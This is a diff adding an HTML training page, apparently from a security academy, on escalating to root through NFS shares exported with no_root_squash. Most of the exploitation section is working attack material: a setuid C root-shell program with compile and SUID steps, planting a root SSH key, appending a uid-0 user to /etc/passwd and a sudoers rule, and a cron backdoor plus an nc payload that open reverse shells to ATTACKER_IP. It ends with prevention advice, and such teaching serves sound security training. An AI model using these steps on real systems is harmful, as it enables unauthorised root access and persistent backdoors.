@@ -1,0 +1,930 @@
+<!DOCTYPE html>
+<html lang="en" dir="ltr">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>NFS Privilege Escalation - CYBRED Academy</title>
+
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;600;700;800&display=swap" rel="stylesheet">
+
+<style>
+/* Scrollbar width */
+::-webkit-scrollbar {
+    width: 6px;
+    height: 6px;
+}
+
+/* Track */
+::-webkit-scrollbar-track {
+    background: transparent;
+}
+
+/* Thumb */
+::-webkit-scrollbar-thumb {
+    background: #ff2b2b;
+    border-radius: 999px;
+}
+
+/* Hover */
+::-webkit-scrollbar-thumb:hover {
+    background: #ff4040;
+}
+
+*{
+    margin:0;
+    padding:0;
+    box-sizing:border-box;
+}
+
+html{
+    scroll-behavior:smooth;
+}
+
+body{
+    font-family:'Inter',sans-serif;
+    background:#050505;
+    color:#fff;
+    overflow-x:hidden;
+}
+
+.container{
+    width:min(1200px,92%);
+    margin:auto;
+}
+
+section{
+    padding:80px 0;
+}
+
+.section-title{
+    text-align:center;
+    margin-bottom:50px;
+}
+
+.section-title h2{
+    font-size:2.3rem;
+    color:#ff2b2b;
+    margin-bottom:10px;
+}
+
+.section-title p{
+    color:#bbb;
+}
+
+/* Navbar */
+
+.navbar{
+    position:fixed;
+    top:0;
+    left:0;
+    width:100%;
+    z-index:1000;
+    background:rgba(5,5,5,.95);
+    backdrop-filter:blur(10px);
+    border-bottom:1px solid #151515;
+}
+
+.nav-container{
+    width:min(1200px,92%);
+    margin:auto;
+    display:flex;
+    justify-content:space-between;
+    align-items:center;
+    height:75px;
+}
+
+.nav-logo img{
+    height:80px;
+    width:auto;
+    display:block;
+}
+
+.nav-links{
+    display:flex;
+    gap:25px;
+}
+
+.nav-links a{
+    color:#fff;
+    text-decoration:none;
+    transition:.3s;
+    font-weight:600;
+}
+
+.nav-links a:hover{
+    color:#ff2b2b;
+}
+
+.hero{
+    padding-top:100px !important;
+}
+
+@media(max-width:768px){
+
+    .nav-container{
+        flex-direction:column;
+        height:auto;
+        padding:15px 0;
+        gap:10px;
+    }
+
+    .nav-links{
+        gap:15px;
+        flex-wrap:wrap;
+        justify-content:center;
+    }
+
+    .nav-links a{
+        font-size:.95rem;
+    }
+
+}
+
+.hero{
+    min-height:100vh;
+    display:flex;
+    align-items:center;
+    justify-content:center;
+    text-align:center;
+    background:
+    radial-gradient(circle at center,
+    rgba(255,0,0,.18),
+    transparent 45%),
+    #050505;
+}
+
+.hero-icon{
+    font-size:5rem;
+    margin-bottom:30px;
+    display:block;
+}
+
+.hero h1{
+    font-size:clamp(2.5rem,5vw,4.5rem);
+    margin-bottom:20px;
+}
+
+.hero p{
+    max-width:850px;
+    margin:auto;
+    color:#d0d0d0;
+    font-size:1.1rem;
+    line-height:2;
+}
+
+.cards{
+    display:grid;
+    grid-template-columns:repeat(auto-fit,minmax(320px,1fr));
+    gap:25px;
+}
+
+.card{
+    background:#111;
+    border:1px solid #222;
+    border-radius:18px;
+    padding:25px;
+    transition:.3s;
+}
+
+.card:hover{
+    transform:translateY(-6px);
+    border-color:#ff2b2b;
+}
+
+.card h3{
+    color:#ff2b2b;
+    margin-bottom:15px;
+    font-size:1.4rem;
+}
+
+.card p{
+    color:#ddd;
+    line-height:1.9;
+    margin-bottom:15px;
+}
+
+.card ul{
+    padding-right:0;
+    padding-left:20px;
+    list-style-type:none;
+}
+
+.card li{
+    margin-bottom:10px;
+    color:#ddd;
+    position:relative;
+    padding-left:20px;
+}
+
+.card li::before{
+    content:"▸";
+    position:absolute;
+    left:0;
+    color:#ff2b2b;
+}
+
+.highlight{
+    background:#0d0d0d;
+}
+
+.code-block{
+    background:#000;
+    border:1px solid #222;
+    border-radius:12px;
+    padding:20px;
+    margin:20px 0;
+    overflow-x:auto;
+}
+
+.code-block pre{
+    font-family:'Courier New',monospace;
+    font-size:0.9rem;
+    color:#00ff00;
+    line-height:1.8;
+}
+
+.code-label{
+    display:inline-block;
+    background:#ff2b2b;
+    color:#fff;
+    padding:4px 12px;
+    border-radius:6px;
+    font-size:0.8rem;
+    font-weight:600;
+    margin-bottom:10px;
+}
+
+.step-number{
+    display:inline-block;
+    background:#ff2b2b;
+    color:#fff;
+    width:35px;
+    height:35px;
+    border-radius:50%;
+    text-align:center;
+    line-height:35px;
+    font-weight:700;
+    margin-left:10px;
+}
+
+.warning-box{
+    background:rgba(255,43,43,0.1);
+    border-left:4px solid #ff2b2b;
+    padding:20px;
+    border-radius:8px;
+    margin:20px 0;
+}
+
+.warning-box strong{
+    color:#ff2b2b;
+    display:block;
+    margin-bottom:8px;
+}
+
+.note-box{
+    background:rgba(255,255,255,0.05);
+    border-left:4px solid #666;
+    padding:20px;
+    border-radius:8px;
+    margin:20px 0;
+}
+
+.note-box strong{
+    color:#fff;
+    display:block;
+    margin-bottom:8px;
+}
+
+footer{
+    text-align:center;
+    padding:30px;
+    border-top:1px solid #111;
+    color:#777;
+}
+
+@media(max-width:768px){
+
+    section{
+        padding:60px 0;
+    }
+
+    .hero{
+        min-height:auto;
+        padding:70px 0;
+    }
+
+    .hero-icon{
+        font-size:3.5rem;
+    }
+
+    .hero p{
+        font-size:1rem;
+    }
+
+    .section-title h2{
+        font-size:1.8rem;
+    }
+
+}
+
+.toc{
+    background:#111;
+    border:1px solid #222;
+    border-radius:18px;
+    padding:30px;
+    margin-bottom:40px;
+}
+
+.toc h3{
+    color:#ff2b2b;
+    margin-bottom:20px;
+    font-size:1.5rem;
+}
+
+.toc ul{
+    list-style-type:none;
+}
+
+.toc li{
+    margin-bottom:12px;
+}
+
+.toc a{
+    color:#ddd;
+    text-decoration:none;
+    transition:.3s;
+    display:block;
+    padding:8px 15px;
+    border-radius:8px;
+}
+
+.toc a:hover{
+    background:#1a1a1a;
+    color:#ff2b2b;
+    padding-left:25px;
+}
+
+</style>
+</head>
+
+<body>
+    <nav class="navbar">
+        <div class="nav-container">
+            <a href="#top" class="nav-logo">
+                <img src="CYBRED.png" alt="CYBRED">
+            </a>
+            <div class="nav-links">
+                <a href="#concept">Concept</a>
+                <a href="#enumeration">Enumeration</a>
+                <a href="#exploitation">Exploitation</a>
+                <a href="#summary">Summary</a>
+            </div>
+        </div>
+    </nav>
+
+<!-- HERO -->
+
+<section class="hero" id="top">
+    <div class="container">
+        <span class="hero-icon">📁</span>
+        <h1>NFS Privilege Escalation</h1>
+        <p>
+            A comprehensive guide to exploiting misconfigured NFS shares for privilege escalation.
+            Learn how attackers leverage the no_root_squash option to gain root access through
+            shared folders, SUID binaries, and remote file manipulation.
+        </p>
+    </div>
+</section>
+
+<!-- TABLE OF CONTENTS -->
+
+<section>
+    <div class="container">
+        <div class="toc">
+            <h3>📑 Table of Contents</h3>
+            <ul>
+                <li><a href="#concept">1. Understanding NFS Shares</a></li>
+                <li><a href="#enumeration">2. Enumeration & Discovery</a></li>
+                <li><a href="#exploitation">3. Step-by-Step Exploitation</a></li>
+                <li><a href="#summary">4. Summary & Best Practices</a></li>
+            </ul>
+        </div>
+    </div>
+</section>
+
+<!-- SECTION 1: CONCEPT -->
+
+<section id="concept">
+    <div class="container">
+        <div class="section-title">
+            <h2>1. Understanding NFS Shares</h2>
+            <p>Network File Sharing and privilege escalation vectors</p>
+        </div>
+
+        <div class="cards">
+            <div class="card">
+                <h3>📚 What is NFS?</h3>
+                <p>
+                    NFS (Network File Sharing) is a distributed file system protocol that allows a user on a client
+                    computer to access files over a network much like local storage is accessed. NFS configuration
+                    is kept in the <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">/etc/exports</code> file.
+                </p>
+                <p>
+                    This file is created during the NFS server installation and can usually be read by users.
+                    Privilege escalation vectors are not confined to internal access. Shared folders and remote
+                    management interfaces such as SSH and Telnet can also help you gain root access on the target system.
+                </p>
+                <div class="note-box">
+                    <strong>💡 Key Concept</strong>
+                    Some cases will also require using both vectors, e.g., finding a root SSH private key on the
+                    target system and connecting via SSH with root privileges instead of trying to increase your
+                    current user's privilege level.
+                </div>
+            </div>
+
+            <div class="card">
+                <h3>🔍 The no_root_squash Option</h3>
+                <p>
+                    The critical element for this privilege escalation vector is the
+                    <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">no_root_squash</code> option.
+                </p>
+                <p>
+                    By default, NFS will change the root user to <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">nfsnobody</code>,
+                    stripping any file from operating with root privileges. This is a security measure called
+                    "root squashing".
+                </p>
+                <div class="warning-box">
+                    <strong>⚠️ Critical Finding</strong>
+                    If the <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">no_root_squash</code> option is present
+                    on a writable share, we can create an executable (that would be owned by root) with the SUID
+                    bit set and run it on the target system.
+                </div>
+            </div>
+
+            <div class="card">
+                <h3>🎯 NFS Export Options</h3>
+                <ul>
+                    <li><code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">rw</code> - Read and write access</li>
+                    <li><code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">ro</code> - Read-only access</li>
+                    <li><code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">sync</code> - Synchronous writes (safer)</li>
+                    <li><code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">async</code> - Asynchronous writes (faster but risky)</li>
+                    <li><code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">insecure</code> - Allow ports above 1024</li>
+                    <li><code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">no_root_squash</code> - Don't squash root privileges (DANGEROUS)</li>
+                    <li><code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">root_squash</code> - Squash root to nfsnobody (default)</li>
+                    <li><code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">all_squash</code> - Squash all users to nfsnobody</li>
+                    <li><code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">no_subtree_check</code> - Disable subtree checking</li>
+                </ul>
+            </div>
+
+            <div class="card">
+                <h3>🔗 Another Vector: Network Shell</h3>
+                <p>
+                    Another vector is a misconfigured network shell. This vector can sometimes be seen during
+                    penetration testing engagements when a network backup system is present.
+                </p>
+                <p>
+                    The combination of NFS misconfigurations with other services can create multiple attack paths
+                    to achieve privilege escalation.
+                </p>
+                <div class="note-box">
+                    <strong>💡 Real-World Scenario</strong>
+                    In real engagements, you might find a root SSH private key in an NFS share, then use it to
+                    connect via SSH with root privileges instead of trying to escalate from your current user.
+                </div>
+            </div>
+        </div>
+    </div>
+</section>
+
+<!-- SECTION 2: ENUMERATION -->
+
+<section class="highlight" id="enumeration">
+    <div class="container">
+        <div class="section-title">
+            <h2>2. Enumeration & Discovery</h2>
+            <p>Finding NFS shares and identifying misconfigurations</p>
+        </div>
+
+        <div class="cards">
+            <div class="card">
+                <h3>🔍 Checking NFS Configuration</h3>
+                <p>
+                    On the target system, check the NFS exports file:
+                </p>
+                <div class="code-block">
+                    <span class="code-label">bash</span>
+<pre>cat /etc/exports</pre>
+                </div>
+                <div class="code-block">
+                    <span class="code-label">Example Output</span>
+<pre># /etc/exports: the access control list for filesystems
+# Example for NFSv2 and NFSv3:
+# /srv/homes hostname1(rw,sync,no_subtree_check)
+
+/tmp *(rw,sync,insecure,no_root_squash,no_subtree_check)
+/mnt/sharedfolder *(rw,sync,insecure,no_subtree_check)
+/backups *(rw,sync,insecure,no_root_squash,no_subtree_check)</pre>
+                </div>
+                <div class="warning-box">
+                    <strong>⚠️ Critical Finding</strong>
+                    Notice that /tmp and /backups have the <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">no_root_squash</code> option!
+                    These shares can be exploited for privilege escalation.
+                </div>
+            </div>
+
+            <div class="card">
+                <h3>🛠️ Enumerate Shares Remotely</h3>
+                <p>
+                    From your attacking machine, enumerate the target shares remotely:
+                </p>
+                <div class="code-block">
+                    <span class="code-label">bash (Attacker Machine)</span>
+<pre>showmount -e TARGET_IP</pre>
+                </div>
+                <div class="code-block">
+                    <span class="code-label">Example Output</span>
+<pre>Export list for 10.130.176.105:
+/backups          *
+/mnt/sharedfolder *
+/tmp              *</pre>
+                </div>
+                <div class="note-box">
+                    <strong>💡 Alternative Commands</strong>
+                    <ul style="margin-top:10px;">
+                        <li><code style="background:#222;padding:2px 6px;border-radius:4px;">showmount -e TARGET_IP</code> - List exported shares</li>
+                        <li><code style="background:#222;padding:2px 6px;border-radius:4px;">nmap -p 111,2049 --script=nfs-ls,nfs-statfs,nfs-showmount TARGET_IP</code> - Nmap NFS scripts</li>
+                        <li><code style="background:#222;padding:2px 6px;border-radius:4px;">rpcinfo -p TARGET_IP</code> - Check RPC services</li>
+                    </ul>
+                </div>
+            </div>
+
+            <div class="card">
+                <h3>📋 Identifying Vulnerable Shares</h3>
+                <p>
+                    Look for shares with these dangerous combinations:
+                </p>
+                <ul>
+                    <li><strong>rw + no_root_squash</strong> - Writable AND doesn't squash root (CRITICAL)</li>
+                    <li><strong>rw + all_squash + anonuid/anongid</strong> - Can write as specific user</li>
+                    <li><strong>rw without IP restriction</strong> - Accessible from anywhere (*)</li>
+                    <li><strong>no_subtree_check</strong> - Less secure, allows file moves</li>
+                </ul>
+                <div class="warning-box">
+                    <strong>⚠️ Priority Targets</strong>
+                    Focus on shares with <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">rw</code> and
+                    <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">no_root_squash</code> - these are your primary
+                    targets for privilege escalation.
+                </div>
+            </div>
+
+            <div class="card">
+                <h3>🔍 Checking NFS Services</h3>
+                <p>
+                    Verify NFS services are running on the target:
+                </p>
+                <div class="code-block">
+                    <span class="code-label">bash (Attacker Machine)</span>
+<pre># Check if NFS port is open
+nmap -p 111,2049 TARGET_IP
+
+# Check RPC services
+rpcinfo -p TARGET_IP
+
+# Mount and check permissions
+mkdir /tmp/nfs_test
+mount -t nfs TARGET_IP:/backups /tmp/nfs_test
+ls -la /tmp/nfs_test</pre>
+                </div>
+                <div class="note-box">
+                    <strong>💡 NFS Ports</strong>
+                    NFS typically uses:
+                    <ul style="margin-top:10px;">
+                        <li><strong>Port 111</strong> - RPC (Remote Procedure Call)</li>
+                        <li><strong>Port 2049</strong> - NFS service</li>
+                        <li><strong>Ports 2000-2050</strong> - NFS mountd (varies)</li>
+                    </ul>
+                </div>
+            </div>
+        </div>
+    </div>
+</section>
+
+<!-- SECTION 3: EXPLOITATION -->
+
+<section id="exploitation">
+    <div class="container">
+        <div class="section-title">
+            <h2>3. Step-by-Step Exploitation</h2>
+            <p>Exploiting no_root_squash for privilege escalation</p>
+        </div>
+
+        <div class="cards">
+            <div class="card">
+                <h3><span class="step-number">1</span> Mount the NFS Share</h3>
+                <p>
+                    From your attacking machine, mount the vulnerable share:
+                </p>
+                <div class="code-block">
+                    <span class="code-label">bash (Attacker Machine)</span>
+<pre># Create mount point
+mkdir /tmp/backupsonattackermachine
+
+# Mount the share
+mount -o rw TARGET_IP:/backups /tmp/backupsonattackermachine
+
+# Navigate to mounted share
+cd /tmp/backupsonattackermachine
+
+# Verify mount
+df -h | grep backups</pre>
+                </div>
+                <div class="code-block">
+                    <span class="code-label">Output</span>
+<pre>TARGET_IP:/backups  100G  20G  80G  20% /tmp/backupsonattackermachine</pre>
+                </div>
+                <div class="note-box">
+                    <strong>💡 Mount Options</strong>
+                    <ul style="margin-top:10px;">
+                        <li><code style="background:#222;padding:2px 6px;border-radius:4px;">-o rw</code> - Mount with read-write permissions</li>
+                        <li><code style="background:#222;padding:2px 6px;border-radius:4px;">-o vers=3</code> - Force NFS version 3 (if needed)</li>
+                        <li><code style="background:#222;padding:2px 6px;border-radius:4px;">-o nolock</code> - Disable locking (if needed)</li>
+                    </ul>
+                </div>
+            </div>
+
+            <div class="card">
+                <h3><span class="step-number">2</span> Create Malicious C Program</h3>
+                <p>
+                    Create a simple C program that will spawn a root shell when executed:
+                </p>
+                <div class="code-block">
+                    <span class="code-label">C (nfs.c)</span>
+<pre>#include &lt;stdio.h&gt;
+#include &lt;stdlib.h&gt;
+#include &lt;sys/types.h&gt;
+#include &lt;unistd.h&gt;
+
+int main() {
+    setuid(0);
+    setgid(0);
+    system("/bin/bash");
+    return 0;
+}</pre>
+                </div>
+                <div class="note-box">
+                    <strong>💡 Alternative Payloads</strong>
+                    <ul style="margin-top:10px;">
+                        <li><code>system("/bin/bash -p")</code> - Preserve privileges</li>
+                        <li><code>system("cp /bin/bash /tmp/rootbash; chmod +s /tmp/rootbash")</code> - Create SUID bash</li>
+                        <li><code>system("echo 'root:password' | chpasswd")</code> - Change root password</li>
+                        <li><code>system("nc ATTACKER_IP 4444 -e /bin/bash")</code> - Reverse shell</li>
+                    </ul>
+                </div>
+            </div>
+
+            <div class="card">
+                <h3><span class="step-number">3</span> Compile and Set SUID</h3>
+                <p>
+                    Compile the C code and set the SUID bit. Since we're on a no_root_squash share,
+                    the file will be owned by root on the target system:
+                </p>
+                <div class="code-block">
+                    <span class="code-label">bash (Attacker Machine)</span>
+<pre># Compile the exploit
+gcc nfs.c -o nfs -w -static
+
+# Set SUID bit
+chmod +s nfs
+
+# Verify permissions
+ls -l nfs</pre>
+                </div>
+                <div class="code-block">
+                    <span class="code-label">Output</span>
+<pre>-rwsr-sr-x 1 root root 16712 Jun 17 16:24 nfs</pre>
+                </div>
+                <div class="warning-box">
+                    <strong>⚠️ Important</strong>
+                    You should also make sure that the file is owned by root (i.e., root:root). On a no_root_squash
+                    share, files created by root on the client will be owned by root on the server!
+                </div>
+            </div>
+
+            <div class="card">
+                <h3><span class="step-number">4</span> Execute on Target</h3>
+                <p>
+                    Switch back to the target system and execute the uploaded binary:
+                </p>
+                <div class="code-block">
+                    <span class="code-label">bash (Target Machine)</span>
+<pre># Check current user
+id
+whoami
+# Output: john
+
+# Navigate to the mounted share
+cd /backups
+
+# List files
+ls -l</pre>
+                </div>
+                <div class="code-block">
+                    <span class="code-label">Output</span>
+<pre>total 24
+-rwsr-sr-x 1 root root 16712 Jun 17 16:24 nfs
+-rw-r--r-- 1 root root    76 Jun 17 16:24 nfs.c</pre>
+                </div>
+                <div class="code-block">
+                    <span class="code-label">bash</span>
+<pre># Execute the exploit
+./nfs
+
+# Check privileges
+id
+whoami</pre>
+                </div>
+                <div class="code-block">
+                    <span class="code-label">Output</span>
+<pre>uid=0(root) gid=0(root) groups=0(root),4(adm),24(cdrom),27(sudo),30(dip),46(plugdev),120(lpadmin),131(lxd),132(sambashare),1000(john)
+
+root</pre>
+                </div>
+                <div class="warning-box">
+                    <strong>✅ Success!</strong>
+                    The nfs executable has the SUID bit set on the target system and runs with root privileges.
+                    You now have full administrative access to the system!
+                </div>
+            </div>
+
+            <div class="card">
+                <h3>🎯 Alternative: Create SSH Key</h3>
+                <p>
+                    Instead of a SUID binary, you can create an SSH authorized_keys file for root:
+                </p>
+                <div class="code-block">
+                    <span class="code-label">bash (Attacker Machine)</span>
+<pre># Generate SSH key pair
+ssh-keygen -t rsa -b 4096 -f /tmp/root_key
+
+# Mount the share
+mount -o rw TARGET_IP:/backups /tmp/nfs_mount
+
+# Create .ssh directory for root
+mkdir -p /tmp/nfs_mount/root/.ssh
+
+# Copy your public key
+cp /tmp/root_key.pub /tmp/nfs_mount/root/.ssh/authorized_keys
+
+# Set proper permissions
+chmod 700 /tmp/nfs_mount/root/.ssh
+chmod 600 /tmp/nfs_mount/root/.ssh/authorized_keys</pre>
+                </div>
+                <div class="code-block">
+                    <span class="code-label">bash (Attacker Machine)</span>
+<pre># Connect via SSH as root
+ssh -i /tmp/root_key root@TARGET_IP</pre>
+                </div>
+                <div class="note-box">
+                    <strong>💡 Why This Works</strong>
+                    Since the share has no_root_squash, the files you create are owned by root on the target.
+                    When you SSH in, the authorized_keys file is already in place with root ownership!
+                </div>
+            </div>
+
+            <div class="card">
+                <h3>🎯 Alternative: Modify System Files</h3>
+                <p>
+                    If a critical system directory is shared with no_root_squash, you can modify system files:
+                </p>
+                <div class="code-block">
+                    <span class="code-label">bash (Attacker Machine)</span>
+<pre># Mount /etc share (if exported)
+mount -o rw TARGET_IP:/etc /tmp/nfs_etc
+
+# Add a new root user
+echo 'hacker:$1$THM$WnbwlliCqxFRQepUTCkUT1:0:0:root:/root:/bin/bash' >> /tmp/nfs_etc/passwd
+
+# Or modify sudoers
+echo 'hacker ALL=(ALL) NOPASSWD:ALL' >> /tmp/nfs_etc/sudoers</pre>
+                </div>
+                <div class="warning-box">
+                    <strong>⚠️ Caution</strong>
+                    Modifying system files can break the target system. Always prefer creating SUID binaries
+                    or SSH keys over modifying critical system files.
+                </div>
+            </div>
+
+            <div class="card">
+                <h3>🎯 Alternative: Create Cron Job</h3>
+                <p>
+                    If /etc/cron.d is shared, you can create a cron job that runs as root:
+                </p>
+                <div class="code-block">
+                    <span class="code-label">bash (Attacker Machine)</span>
+<pre># Mount cron directory
+mount -o rw TARGET_IP:/etc/cron.d /tmp/nfs_cron
+
+# Create reverse shell cron job
+cat > /tmp/nfs_cron/backdoor << 'EOF'
+* * * * * root bash -c 'bash -i >& /dev/tcp/ATTACKER_IP/4444 0>&1'
+EOF
+
+# Set permissions
+chmod 644 /tmp/nfs_cron/backdoor</pre>
+                </div>
+                <div class="code-block">
+                    <span class="code-label">bash (Attacker Machine)</span>
+<pre># Start listener
+nc -nlvp 4444
+
+# Wait up to 1 minute for cron to execute</pre>
+                </div>
+            </div>
+        </div>
+    </div>
+</section>
+
+<!-- SUMMARY -->
+
+<section class="highlight" id="summary">
+    <div class="container">
+        <div class="section-title">
+            <h2>Summary & Best Practices</h2>
+            <p>Key takeaways and prevention strategies</p>
+        </div>
+
+        <div class="cards">
+            <div class="card">
+                <h3>🎯 Key Takeaways</h3>
+                <ul>
+                    <li>Always check <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">/etc/exports</code> on target systems</li>
+                    <li>Use <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">showmount -e TARGET_IP</code> to enumerate shares remotely</li>
+                    <li>Focus on shares with <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">no_root_squash</code> option</li>
+                    <li>Create SUID binaries on mounted shares for privilege escalation</li>
+                    <li>Alternative: Create SSH keys, modify system files, or create cron jobs</li>
+                    <li>Files created by root on client are owned by root on server (with no_root_squash)</li>
+                    <li>Combine NFS exploitation with other vectors for maximum impact</li>
+                </ul>
+            </div>
+
+            <div class="card">
+                <h3>🛡️ Prevention Strategies</h3>
+                <ul>
+                    <li>Never use <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">no_root_squash</code> unless absolutely necessary</li>
+                    <li>Restrict NFS exports to specific IP addresses (not *)</li>
+                    <li>Use <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">root_squash</code> (default) on all shares</li>
+                    <li>Implement firewall rules to restrict NFS access</li>
+                    <li>Use NFSv4 with Kerberos authentication</li>
+                    <li>Regularly audit NFS exports and permissions</li>
+                    <li>Monitor for unauthorized NFS mount attempts</li>
+                    <li>Use <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">noexec</code> option on shares when possible</li>
+                </ul>
+                <div class="code-block">
+                    <span class="code-label">/etc/exports (Secure Configuration)</span>
+<pre># BAD - allows root access from anywhere
+/backups *(rw,sync,no_root_squash,no_subtree_check)
+
+# GOOD - restricts to specific IP with root squashing
+/backups 192.168.1.100(rw,sync,root_squash,no_subtree_check)
+
+# BETTER - read-only with root squashing
+/backups 192.168.1.0/24(ro,sync,root_squash,no_subtree_check)</pre>
+                </div>
+            </div>
+
+            <div class="card">
+                <h3>📚 Essential Commands</h3>
+                <ul>
+                    <li><strong>Check exports:</strong> <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">cat /etc/exports</code></li>
+                    <li><strong>List shares remotely:</strong> <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">showmount -e TARGET_IP</code></li>
+                    <li><strong>Mount share:</strong> <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">mount -o rw TARGET_IP:/share /mnt</code></li>
+                    <li><strong>Check NFS ports:</strong> <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">nmap -p 111,2049 TARGET_IP</code></li>
+                    <li><strong>Compile exploit:</strong> <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">gcc exploit.c -o exploit -w -static</code></li>
+                    <li><strong>Set SUID:</strong> <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">chmod +s exploit</code></li>
+                    <li><strong>Unmount:</strong> <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">umount /mnt</code></li>
+                </ul>
+            </div>
+
+            <div class="card">
+                <h3>🚨 Common Mistakes to Avoid</h3>
+                <ul>
+                    <li>Don't forget to use <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">-static</code> when compiling (ensures binary works on target)</li>
+                    <li>Don't forget to set SUID bit (<code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">chmod +s</code>)</li>
+                    <li>Don't forget to verify file ownership is root:root</li>
+                    <li>Don't try to execute from the attacker machine - must execute on target</li>
+                    <li>Don't forget to unmount shares after exploitation</li>
+                    <li>Don't modify critical system files unless necessary</li>
+                    <li>Don't forget to clean up your exploit files</li>
+                    <li>Don't assume all NFS shares are exploitable - check for no_root_squash</li>
+                </ul>
+            </div>
+        </div>
+    </div>
+</section>
+
+<footer>
+    CYBRED Academy © 2026
+</footer>
+
+</body>
+</html>
